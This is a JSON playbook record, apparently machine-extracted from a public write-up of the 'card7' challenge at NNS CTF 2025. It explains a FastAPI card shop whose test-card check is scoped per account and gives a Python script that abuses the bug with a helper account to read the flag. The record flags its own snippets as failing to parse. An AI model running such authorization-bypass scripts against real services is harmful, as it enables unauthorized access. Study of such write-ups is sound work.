@@ -1,0 +1,279 @@
+{
+  "id": "norske-nokkelsnikere-nns-ctf-2025-4398b26628f6",
+  "technique_id": "TECH-969CB850C8132C4F",
+  "name": "card7",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "general",
+  "platform": "Nns CTF 2025",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Looking at the source code (card7/init.py), we see that the application is a FastAPI app simulating a card shop. Each account starts with some balance and owns a few “cards”. You can buy cards (if you have enough balance). You can also test a card for free — but only for 5 seconds. After that, the card is revoked. The critical function is this: What it does: When you “test” a card, it sets is_testing_card = True. It gives you the card temporarily (account.cards.append(card_id)). After 5 seconds, it removes the card. Now, check the flag endpoint:",
+  "concept": "The app only sets account.is_testing_card for one user, not globally. The logic should have been something like: Instead, it checks only the requester’s account. This creates a race condition / scope validation bug: One account can hold the flag card in testing mode. Another account can then call /flag and pass validation.",
+  "objective": "Reproduce the documented solution for card7 and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "1. Understanding the Backend",
+    "1. Understanding the Backend (command 2)",
+    "2. Vulnerability: **Incorrect Scope of Validation",
+    "4. Exploit Script"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "norske-nokkelsnikere/nns-ctf-2025",
+    "url": "https://github.com/norske-nokkelsnikere/nns-ctf-2025/blob/809215777309f17e658dcace45992410ed3f9883/writeups/misc/card7/Davidslingshot/README.md",
+    "author": "norske-nokkelsnikere",
+    "license": "not stated",
+    "path": "writeups/misc/card7/Davidslingshot/README.md",
+    "commit": "809215777309f17e658dcace45992410ed3f9883",
+    "retrieved_at": "2026-11-27T10:24:50.364845+00:00",
+    "content_sha256": "227e5561f99809902f45c5d60abfefc2c05827e93656588087875e672961ef2d",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "c757e67dd80cde9eb5f438b75b246a4f3e6db4d90da68f1f68b0eca80bf96660",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 4,
+      "passed": 0,
+      "failed": 4,
+      "skipped": 0,
+      "failures": [
+        {
+          "step": 1,
+          "kind": "python",
+          "error": "python: SyntaxError: invalid syntax (<step-1>, line 2)"
+        },
+        {
+          "step": 2,
+          "kind": "python",
+          "error": "python: SyntaxError: invalid syntax (<step-2>, line 2)"
+        },
+        {
+          "step": 3,
+          "kind": "python",
+          "error": "python: SyntaxError: invalid syntax (<step-3>, line 3)"
+        },
+        {
+          "step": 4,
+          "kind": "python",
+          "error": "python: SyntaxError: unmatched ')' (<step-4>, line 14)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/norske-nokkelsnikere/nns-ctf-2025/blob/809215777309f17e658dcace45992410ed3f9883/writeups/misc/card7/Davidslingshot/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/norske-nokkelsnikere/nns-ctf-2025/blob/809215777309f17e658dcace45992410ed3f9883/writeups/misc/card7/Davidslingshot/README.md"
+  ],
+  "source_repository": "norske-nokkelsnikere/nns-ctf-2025",
+  "author": "norske-nokkelsnikere",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 0/4 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:24:50.364883+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "card7",
+      "general",
+      "Nns CTF 2025"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "1-understanding-the-backend",
+      "phase": "analysis",
+      "title": "1. Understanding the Backend",
+      "action": "Looking at the source code (card7/init.py), we see that the application is a FastAPI app simulating a card shop. Each account starts with some balance and owns a few “cards”. You can buy cards (if you have enough balance). You can also test a card for free — but only for 5 seconds. After that, the card is revoked. The critical function is this: What it does: When you “test” a card, it sets is_testing_card = True. It gives you the card temporarily (account.cards.append(card_id)). After 5 seconds,",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "@app.post(\"/cards/{card_id}/test\")\nasync def test_card(card_id: CardId, token: <REDACTED_SECRET>\n    account = ACCOUNTS[token]\n\n    if account.is_testing_card:\n        return JSONResponse({\"detail\": \"already testing something else\"}, status_code=400)\n    if card_id in account.cards:\n        return JSONResponse({\"detail\": \"you already own this\"}, status_code=400)\n\n    account.is_testing_card = True\n    account.cards.append(card_id)\n\n    async def revoke_test_card():\n        await asyncio.sleep(5)\n        account.cards.remove(card_id)\n        account.is_testing_card = False\n    asyncio.create_task(revoke_test_card())",
+      "language": "python",
+      "tool": "",
+      "expected": "we see that the application is a FastAPI app simulating a card shop.",
+      "next_step": "2. Vulnerability: **Incorrect Scope of Validation**",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "1-understanding-the-backend-command-2",
+      "phase": "analysis",
+      "title": "1. Understanding the Backend (command 2)",
+      "action": "Looking at the source code (card7/init.py), we see that the application is a FastAPI app simulating a card shop. Each account starts with some balance and owns a few “cards”. You can buy cards (if you have enough balance). You can also test a card for free — but only for 5 seconds. After that, the card is revoked. The critical function is this: What it does: When you “test” a card, it sets is_testing_card = True. It gives you the card temporarily (account.cards.append(card_id)). After 5 seconds,",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "@app.get(\"/flag\")\nasync def get_flag(token: <REDACTED_SECRET>\n    account = ACCOUNTS[token]\n    if account.is_testing_card:\n        return JSONResponse({\"detail\": \"nice try :)\"}, status_code=400)\n\n    if not CardId.FLAG in account.cards:\n        return JSONResponse({\"detail\": \"get the flag first :)\"}, status_code=400)\n\n    return FLAG",
+      "language": "python",
+      "tool": "",
+      "expected": "we see that the application is a FastAPI app simulating a card shop.",
+      "next_step": "2. Vulnerability: **Incorrect Scope of Validation**",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-vulnerability-incorrect-scope-of-validation",
+      "phase": "analysis",
+      "title": "2. Vulnerability: **Incorrect Scope of Validation**",
+      "action": "The app only sets account.is_testing_card for one user, not globally. The logic should have been something like: Instead, it checks only the requester’s account. This creates a race condition / scope validation bug: One account can hold the flag card in testing mode. Another account can then call /flag and pass validation.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# (hypothetical fix)\nif any(acc.is_testing_card for acc in ACCOUNTS.values()):\n    block request",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "4. Exploit Script",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-exploit-script",
+      "phase": "exploitation",
+      "title": "4. Exploit Script",
+      "action": "Here’s a Python script to automate the exploit:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import requests\nimport json\nimport time\n\nBASE_URL = \"https://5f9e0fba-64bb-42e3-80d8-9b3b2d28b1ee.chall.nnsc.tf\"\n\ndef create_account():\n    \"\"\"Creates a new account and returns its token.\"\"\"\n    print(\"Creating a new account...\")\n    response = requests.post(f\"{BASE_URL}/accounts/@me\")\n    if response.status_code != 200:\n        print(f\"Failed to create account. Status code: {response.status_code}\")\n        return None\n    token = <REDACTED_SECRET>\"token\")\n    print(f\"Account created with token: <REDACTED_SECRET>\")\n    return token\n\ndef test_card(token: str, card_id: str):\n    \"\"\"Tests a card with the given token.\"\"\"\n    print(f\"Attempting to test card '{card_id}'...\")\n    response = requests.post(\n        f\"{BASE_URL}/cards/{card_id}/test\",\n        headers={\"Token\": token}\n    )\n    if response.status_code != 200:\n        print(f\"Test failed with status code {response.status_code}: {response.text}\")\n    else:\n        print(\"Card test initiated successfully.\")\n\ndef get_flag(token: <REDACTED_SECRET>\n    \"\"\"Attempts to retrieve the flag with the given token.\"\"\"\n    print(\"Attempting to get the flag...\")\n    response = requests.get(\n        f\"{BASE_URL}/flag\",\n        headers={\"Token\": token}\n    )\n    if response.status_code == 200:\n        print(\"\\nExploit successful! Flag retrieved:\")\n        print(response.text)\n    else:\n        print(f\"\\nFailed to get flag. Status code: {response.status_code}\")\n        print(f\"Response: {response.text}\")\n\ndef main():\n    print(\"Starting race condition exploit.\")\n\n    # Step 1: Use the provided main account token\n    main_token = \"ac6f5a8da316c8012ca67e03544bbfa73fe6b2ff33796e26a8d7d8ecd30fb97e\"\n    print(f\"Using provided main account token: <REDACTED_SECRET>\")\n\n    # Step 2: Create a test account\n    test_token = create_account()\n    if not test_token:\n        return\n\n    # Step 3: Use the test account to \"test\" the flag\n    test_card(test_token, \"flag\")\n\n    print(\"Waiting a moment to ensure the server processed the test request...\")\n    time.sleep(0.5)\n\n    # Step 4: Use the main account to get the flag\n    get_flag(main_token)\n\nif __name__ == \"__main__\":\n    main()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "5. Key Takeaway",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-key-takeaway",
+      "phase": "analysis",
+      "title": "5. Key Takeaway",
+      "action": "The backend mistakenly scoped the is_testing_card check per account, not globally. This allowed a “helper” account to put the system in a testing state while another account bypassed the restriction. Classic example of authorization logic bug + race timing.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "1-understanding-the-backend",
+      "phase": "analysis",
+      "title": "1. Understanding the Backend",
+      "action": "Looking at the source code (card7/init.py), we see that the application is a FastAPI app simulating a card shop. Each account starts with some balance and owns a few “cards”. You can buy cards (if you have enough balance). You can also test a card for free — but only for 5 seconds. After that, the card is revoked. The critical function is this: What it does: When you “test” a card, it sets is_testing_card = True. It gives you the card temporarily (account.cards.append(card_id)). After 5 seconds,",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "@app.post(\"/cards/{card_id}/test\")\nasync def test_card(card_id: CardId, token: <REDACTED_SECRET>\n    account = ACCOUNTS[token]\n\n    if account.is_testing_card:\n        return JSONResponse({\"detail\": \"already testing something else\"}, status_code=400)\n    if card_id in account.cards:\n        return JSONResponse({\"detail\": \"you already own this\"}, status_code=400)\n\n    account.is_testing_card = True\n    account.cards.append(card_id)\n\n    async def revoke_test_card():\n        await asyncio.sleep(5)\n        account.cards.remove(card_id)\n        account.is_testing_card = False\n    asyncio.create_task(revoke_test_card())",
+      "language": "python",
+      "tool": "",
+      "expected": "we see that the application is a FastAPI app simulating a card shop.",
+      "next_step": "2. Vulnerability: **Incorrect Scope of Validation**",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "1-understanding-the-backend-command-2",
+      "phase": "analysis",
+      "title": "1. Understanding the Backend (command 2)",
+      "action": "Looking at the source code (card7/init.py), we see that the application is a FastAPI app simulating a card shop. Each account starts with some balance and owns a few “cards”. You can buy cards (if you have enough balance). You can also test a card for free — but only for 5 seconds. After that, the card is revoked. The critical function is this: What it does: When you “test” a card, it sets is_testing_card = True. It gives you the card temporarily (account.cards.append(card_id)). After 5 seconds,",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "@app.get(\"/flag\")\nasync def get_flag(token: <REDACTED_SECRET>\n    account = ACCOUNTS[token]\n    if account.is_testing_card:\n        return JSONResponse({\"detail\": \"nice try :)\"}, status_code=400)\n\n    if not CardId.FLAG in account.cards:\n        return JSONResponse({\"detail\": \"get the flag first :)\"}, status_code=400)\n\n    return FLAG",
+      "language": "python",
+      "tool": "",
+      "expected": "we see that the application is a FastAPI app simulating a card shop.",
+      "next_step": "2. Vulnerability: **Incorrect Scope of Validation**",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-vulnerability-incorrect-scope-of-validation",
+      "phase": "analysis",
+      "title": "2. Vulnerability: **Incorrect Scope of Validation**",
+      "action": "The app only sets account.is_testing_card for one user, not globally. The logic should have been something like: Instead, it checks only the requester’s account. This creates a race condition / scope validation bug: One account can hold the flag card in testing mode. Another account can then call /flag and pass validation.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# (hypothetical fix)\nif any(acc.is_testing_card for acc in ACCOUNTS.values()):\n    block request",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "4. Exploit Script",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "4-exploit-script",
+      "phase": "exploitation",
+      "title": "4. Exploit Script",
+      "action": "Here’s a Python script to automate the exploit:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import requests\nimport json\nimport time\n\nBASE_URL = \"https://5f9e0fba-64bb-42e3-80d8-9b3b2d28b1ee.chall.nnsc.tf\"\n\ndef create_account():\n    \"\"\"Creates a new account and returns its token.\"\"\"\n    print(\"Creating a new account...\")\n    response = requests.post(f\"{BASE_URL}/accounts/@me\")\n    if response.status_code != 200:\n        print(f\"Failed to create account. Status code: {response.status_code}\")\n        return None\n    token = <REDACTED_SECRET>\"token\")\n    print(f\"Account created with token: <REDACTED_SECRET>\")\n    return token\n\ndef test_card(token: str, card_id: str):\n    \"\"\"Tests a card with the given token.\"\"\"\n    print(f\"Attempting to test card '{card_id}'...\")\n    response = requests.post(\n        f\"{BASE_URL}/cards/{card_id}/test\",\n        headers={\"Token\": token}\n    )\n    if response.status_code != 200:\n        print(f\"Test failed with status code {response.status_code}: {response.text}\")\n    else:\n        print(\"Card test initiated successfully.\")\n\ndef get_flag(token: <REDACTED_SECRET>\n    \"\"\"Attempts to retrieve the flag with the given token.\"\"\"\n    print(\"Attempting to get the flag...\")\n    response = requests.get(\n        f\"{BASE_URL}/flag\",\n        headers={\"Token\": token}\n    )\n    if response.status_code == 200:\n        print(\"\\nExploit successful! Flag retrieved:\")\n        print(response.text)\n    else:\n        print(f\"\\nFailed to get flag. Status code: {response.status_code}\")\n        print(f\"Response: {response.text}\")\n\ndef main():\n    print(\"Starting race condition exploit.\")\n\n    # Step 1: Use the provided main account token\n    main_token = \"ac6f5a8da316c8012ca67e03544bbfa73fe6b2ff33796e26a8d7d8ecd30fb97e\"\n    print(f\"Using provided main account token: <REDACTED_SECRET>\")\n\n    # Step 2: Create a test account\n    test_token = create_account()\n    if not test_token:\n        return\n\n    # Step 3: Use the test account to \"test\" the flag\n    test_card(test_token, \"flag\")\n\n    print(\"Waiting a moment to ensure the server processed the test request...\")\n    time.sleep(0.5)\n\n    # Step 4: Use the main account to get the flag\n    get_flag(main_token)\n\nif __name__ == \"__main__\":\n    main()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "5. Key Takeaway",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "5-key-takeaway",
+      "phase": "analysis",
+      "title": "5. Key Takeaway",
+      "action": "The backend mistakenly scoped the is_testing_card check per account, not globally. This allowed a “helper” account to put the system in a testing state while another account bypassed the restriction. Classic example of authorization logic bug + race timing.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:24:51.634302+00:00",
+  "updated_at": "2026-11-27T10:24:51.634319+00:00"
+}
